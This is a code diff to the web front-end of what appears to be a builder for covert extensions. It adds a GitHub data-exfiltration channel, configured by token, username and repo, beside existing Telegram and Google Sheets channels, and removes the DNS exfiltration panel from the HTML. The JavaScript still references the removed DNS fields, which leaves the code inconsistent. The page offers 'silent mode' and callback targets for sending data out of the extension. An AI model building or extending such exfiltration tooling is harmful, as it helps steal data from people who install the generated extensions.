@@ -36,7 +36,7 @@
             <button id="generateBtn" onclick="generateExtension()" style="background: #10b981; border: none; color: white; border-radius: 6px; padding: 10px 14px; cursor: pointer; margin-top: 6px;">Generate Extension</button>
         </div>
 
-        <div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
+<div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
             <h2 style="font-size: 18px; color: #323f58; margin-bottom: 10px;">Classic HTTP/S Callback Methods</h2>
             <p style="color: #5d688c; margin-bottom: 16px;">Configure silent mode and callback targets for extension requests.</p>
             <div style="margin-bottom: 16px; padding: 12px 0; border-top: 1px solid #e2e8f0; border-bottom: 1px solid #e2e8f0;">
@@ -85,10 +85,24 @@
                 </div>
                 <div style="margin-bottom: 12px;">
                     <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
+                        <input type="radio" name="exfilOption" id="callGithub" value="github" style="margin-right: 8px; cursor: pointer;">
+                        Call GitHub
+                    </label>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
+                        <input type="radio" name="exfilOption" id="callGithubDebug" value="githubdebug" style="margin-right: 8px; cursor: pointer;">
+                        Call GitHub with debugging enabled
+                    </label>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
                         <input type="radio" name="exfilOption" id="exfilNothing" value="" style="margin-right: 8px; cursor: pointer;">
                         Nothing
                     </label>
                 </div>
+                
+                <!-- Telegram Fields Container -->
                 <div id="telegramFields" style="display: none; margin-top: 12px; padding: 12px; border: 1px solid #e2e8f0; border-radius: 8px; background: #f8fafc;">
                     <div style="margin-bottom: 10px;">
                         <div style="display: flex; align-items: center; justify-content: space-between; margin-bottom: 6px; gap: 8px;">
@@ -102,31 +116,20 @@
                         <input type="text" id="telegramChatId" placeholder="e.g. 123456789" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
                     </div>
                 </div>
-            </div>
-        </div>
 
-        <div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
-            <h2 style="font-size: 18px; color: #323f58; margin-bottom: 10px;">DNS Method</h2>
-            <p style="color: #5d688c; margin-bottom: 16px;">Configure DNS-based data exfiltration.</p>
-            <div>
-                <div style="margin-bottom: 12px;">
-                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
-                        <input type="radio" name="exfilOption" id="enableDnsExfil" value="dns" style="margin-right: 8px; cursor: pointer;">
-                        Enable DNS Exfiltration
-                    </label>
-                </div>
-                <div id="dnsFields" style="display: none; margin-top: 12px; padding: 12px; border: 1px solid #e2e8f0; border-radius: 8px; background: #f8fafc;">
+                <!-- GitHub Fields Container (New) -->
+                <div id="githubFields" style="display: none; margin-top: 12px; padding: 12px; border: 1px solid #e2e8f0; border-radius: 8px; background: #f8fafc;">
                     <div style="margin-bottom: 10px;">
-                        <label for="ownedDomainName" style="display: block; color: #5d688c; margin-bottom: 6px;">Owned Domain Name</label>
-                        <input type="text" id="ownedDomainName" placeholder="e.g. example.com" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                        <label for="githubToken" style="display: block; color: #5d688c; margin-bottom: 6px;">GitHub Token</label>
+                        <input type="text" id="githubToken" placeholder="e.g. github_pat_xxx" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
                     </div>
                     <div style="margin-bottom: 10px;">
-                        <label for="encodingAlphabet" style="display: block; color: #5d688c; margin-bottom: 6px;">Encoding Alphabet</label>
-                        <input type="text" id="encodingAlphabet" placeholder="e.g. ABCDEFGHIJKLMNOPQRSTUVWXYZ234567" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                        <label for="githubUsername" style="display: block; color: #5d688c; margin-bottom: 6px;">GitHub Username</label>
+                        <input type="text" id="githubUsername" placeholder="e.g. octocat" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
                     </div>
                     <div>
-                        <label for="dnsResolverIp" style="display: block; color: #5d688c; margin-bottom: 6px;">DNS Resolver IP</label>
-                        <input type="text" id="dnsResolverIp" placeholder="e.g. 172.17.0.1" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                        <label for="githubRepo" style="display: block; color: #5d688c; margin-bottom: 6px;">GitHub Repo</label>
+                        <input type="text" id="githubRepo" placeholder="e.g. my-repository" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
                     </div>
                 </div>
             </div>
@@ -185,6 +188,13 @@ function toggleGsheetFields() {
     gsheetFields.style.display = shouldShow ? 'block' : 'none';
 }
 
+function toggleGithubFields() {
+    const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
+    const githubFields = document.getElementById('githubFields');
+    const shouldShow = exfilOption && (exfilOption.value === 'github' || exfilOption.value === 'githubdebug');
+    githubFields.style.display = shouldShow ? 'block' : 'none';
+}
+
 function toggleDnsFields() {
     const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
     const dnsFields = document.getElementById('dnsFields');
@@ -196,12 +206,14 @@ document.querySelectorAll('input[name="exfilOption"]').forEach((radio) => {
     radio.addEventListener('change', () => {
         toggleTelegramFields();
         toggleGsheetFields();
+        toggleGithubFields();
         toggleDnsFields();
     });
 });
 
 toggleTelegramFields();
 toggleGsheetFields();
+toggleGithubFields();
 toggleDnsFields();
 
 async function generateExtension() {
@@ -214,6 +226,9 @@ async function generateExtension() {
     const telegramChatId = document.getElementById('telegramChatId');
     const telegramBotToken = document.getElementById('telegramBotToken');
     const gsheetScriptToken = document.getElementById('gsheetScriptToken');
+    const githubToken = document.getElementById('githubToken');
+    const githubUsername = document.getElementById('githubUsername');
+    const githubRepo = document.getElementById('githubRepo');
     const ownedDomainName = document.getElementById('ownedDomainName');
     const encodingAlphabet = document.getElementById('encodingAlphabet');
     const dnsResolverIp = document.getElementById('dnsResolverIp');
@@ -245,6 +260,7 @@ async function generateExtension() {
         
         if (exfilOption) {
             let exfilValue = exfilOption.value;
+            
             if (exfilValue === 'gsheet' || exfilValue === 'gsheetdebug') {
                 const tokenValue = (gsheetScriptToken.value || '').trim();
                 if (!tokenValue) {
@@ -255,12 +271,29 @@ async function generateExtension() {
                 }
                 url += '&script_token=' + encodeURIComponent(tokenValue);
             }
+            
             url += '&exfil=' + exfilValue;
 
-            if (exfilOption.value === 'telegram' || exfilOption.value === 'telegram_debug') {
+            if (exfilValue === 'telegram' || exfilValue === 'telegram_debug') {
                 url += '&telegram_chat_id=' + encodeURIComponent(telegramChatId.value);
                 url += '&telegram_bot_token=' + encodeURIComponent(telegramBotToken.value);
             }
+
+            if (exfilValue === 'github' || exfilValue === 'githubdebug') {
+                const ghTokenVal = (githubToken.value || '').trim();
+                const ghUserVal = (githubUsername.value || '').trim();
+                const ghRepoVal = (githubRepo.value || '').trim();
+                if (!ghTokenVal || !ghUserVal || !ghRepoVal) {
+                    alert('GitHub Token, GitHub Username, and GitHub Repo are required for GitHub exfiltration options.');
+                    btn.disabled = false;
+                    btn.style.opacity = '1';
+                    return;
+                }
+                url += '&github_token=' + encodeURIComponent(ghTokenVal);
+                url += '&github_username=' + encodeURIComponent(ghUserVal);
+                url += '&github_repo=' + encodeURIComponent(ghRepoVal);
+            }
+
             if (exfilValue === 'dns') {
                 const domain = (ownedDomainName.value || '').trim();
                 const alphabet = (encodingAlphabet.value || '').trim();
